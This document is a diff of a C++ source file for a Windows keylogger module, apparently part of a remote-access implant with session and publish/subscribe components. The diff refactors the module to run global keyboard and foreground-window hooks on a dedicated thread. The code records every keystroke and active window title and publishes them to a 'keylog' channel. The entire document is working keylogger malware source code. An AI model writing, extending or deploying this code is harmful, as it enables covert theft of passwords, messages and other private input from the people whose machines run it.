@@ -1,49 +1,20 @@
 #include "modules/keylogger.hpp"
 #include "core/session.hpp"
 #include "core/pubsub_broker.hpp"
+#include <thread>
+#include <mutex>
+#include <iostream>
 
-KeyLogger* KeyLogger::m_instance = nullptr;
-
-KeyLogger::KeyLogger(std::weak_ptr<Session> session) : 
-    m_session(session), m_running(true), m_hook(nullptr) { m_instance = this; }
-KeyLogger::~KeyLogger() { 
-    m_instance = nullptr; 
-    stop("", {});
-}
-
-void KeyLogger::start(const std::string& sub_action, const std::vector<std::string>& args) {
-    m_running  = true;
-    m_hook = SetWindowsHookEx(WH_KEYBOARD_LL, keyboard_proc, NULL, 0);
-    m_winHook = SetWinEventHook(
-        EVENT_SYSTEM_FOREGROUND,
-        EVENT_SYSTEM_FOREGROUND,
-        NULL,
-        winevent_proc,
-        0, 0,
-        WINEVENT_OUTOFCONTEXT | WINEVENT_SKIPOWNPROCESS
-    );
-
-    MSG msg;
-    while (m_running) {
-        while (GetMessage(&msg, NULL, 0, 0)) {
-            TranslateMessage(&msg);
-            DispatchMessage(&msg);
-        }
-    }
-    UnhookWindowsHookEx(m_hook);
-    m_hook = nullptr;
-    UnhookWinEvent(m_winHook);
-    m_winHook = nullptr;
-}
-void KeyLogger::stop(const std::string& sub_action, const std::vector<std::string>& args) {
-    m_running = false;
-    PostQuitMessage(0);
-}
-void KeyLogger::run(const std::string& sub_action, const std::vector<std::string>& args) {}
+static HHOOK g_keyhook = nullptr;
+static HWINEVENTHOOK g_winHook = nullptr;
+static int g_instance_count = 0;
+static std::mutex g_mtx;
+static std::thread g_thread;
+static DWORD g_thread_id = 0;
 
 // -------------------------------- PRIVATE METHODS --------------------------------
 
-void KeyLogger::log_keystroke(int key) {
+std::string log_keystroke(int key) {
     std::string tmp;
     if (key == VK_BACK) 														    tmp = "[BACKSPACE]";
         else if (key == VK_RETURN) 													tmp = "[ENTER]";
@@ -80,17 +51,19 @@ void KeyLogger::log_keystroke(int key) {
         else if (key >= '0' && key <= '9') 											tmp = char(key);
         else																		tmp = "[" + std::to_string(key) + "]";
     
-    PubSubBroker::get_instance().publish("keylog", (const uint8_t*)tmp.c_str(), tmp.size(), true);
+    return tmp;
 }
-LRESULT CALLBACK KeyLogger::keyboard_proc(int nCode, WPARAM wParam, LPARAM lParam) {
-    if (m_instance && nCode >= 0 && wParam == WM_KEYDOWN) {
+LRESULT CALLBACK keyboard_proc(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (nCode >= 0 && wParam == WM_KEYDOWN) {
         KBDLLHOOKSTRUCT* pKeyboard = (KBDLLHOOKSTRUCT*)lParam;
         int key = pKeyboard->vkCode;
-        m_instance->log_keystroke(key);
+        std::string log = log_keystroke(key);
+
+        PubSubBroker::get_instance().publish("keylog", (const uint8_t*)log.c_str(), log.size(), true);
     }
     return CallNextHookEx(NULL, nCode, wParam, lParam);
 }
-void CALLBACK KeyLogger::winevent_proc(HWINEVENTHOOK hook, DWORD event, HWND hwnd, LONG idObject, LONG idChild, DWORD dwEventThread, DWORD dwmsEventTime) {
+void CALLBACK winevent_proc(HWINEVENTHOOK hook, DWORD event, HWND hwnd, LONG idObject, LONG idChild, DWORD dwEventThread, DWORD dwmsEventTime) {
     if (idObject != OBJID_WINDOW || !hwnd)
         return;
 
@@ -107,3 +80,66 @@ void CALLBACK KeyLogger::winevent_proc(HWINEVENTHOOK hook, DWORD event, HWND hwn
     if (res == "Task Switching") return; // Ignore Alt+Tab window
     PubSubBroker::get_instance().publish("keylog", (const uint8_t*)payload.c_str(), payload.size(), true);
 }
+void HookThreadLoop() {
+    g_keyhook = SetWindowsHookEx(WH_KEYBOARD_LL, keyboard_proc, NULL, 0);
+    g_winHook = SetWinEventHook(
+        EVENT_SYSTEM_FOREGROUND,
+        EVENT_SYSTEM_FOREGROUND,
+        NULL,
+        winevent_proc,
+        0, 0,
+        WINEVENT_OUTOFCONTEXT | WINEVENT_SKIPOWNPROCESS
+    );
+
+    g_thread_id = GetCurrentThreadId();
+    
+    MSG msg;
+    while (GetMessage(&msg, NULL, 0, 0)) {
+        if (msg.message == WM_QUIT) break;
+        TranslateMessage(&msg);
+        DispatchMessage(&msg);
+    }
+
+    if (g_keyhook) { UnhookWindowsHookEx(g_keyhook); g_keyhook = nullptr; }
+    if (g_winHook) { UnhookWinEvent(g_winHook); g_winHook = nullptr; }
+
+    g_thread_id = 0;
+}
+
+
+// -------------------------------- PUBLIC METHODS --------------------------------
+KeyLogger::KeyLogger(std::weak_ptr<Session> session) : m_session(session), m_running(true) {}
+KeyLogger::~KeyLogger() {
+    stop("", {});
+}
+
+void KeyLogger::start(const std::string& sub_action, const std::vector<std::string>& args) {
+    {
+        std::lock_guard<std::mutex> lock(g_mtx);
+        if (g_instance_count == 0) {
+            if (g_thread.joinable()) g_thread.join();
+            g_thread = std::thread(HookThreadLoop);
+
+            // Wait for thread to initialize hook
+            std::this_thread::sleep_for(std::chrono::milliseconds(100));
+        }
+        g_instance_count++;
+    }
+    m_running = true;
+    while(m_running) std::this_thread::sleep_for(std::chrono::milliseconds(100));
+}
+void KeyLogger::stop(const std::string& sub_action, const std::vector<std::string>& args) {
+    if (!m_running) return;
+    m_running = false;
+
+    std::lock_guard<std::mutex> lock(g_mtx);
+    if (g_instance_count > 0) {
+        g_instance_count--;
+        if (g_instance_count == 0) {
+            if (g_thread_id != 0) PostThreadMessage(g_thread_id, WM_QUIT, 0, 0);
+            if (g_thread.joinable()) g_thread.join();
+            g_thread_id = 0;
+        }
+    }
+}
+void KeyLogger::run(const std::string& sub_action, const std::vector<std::string>& args) {}
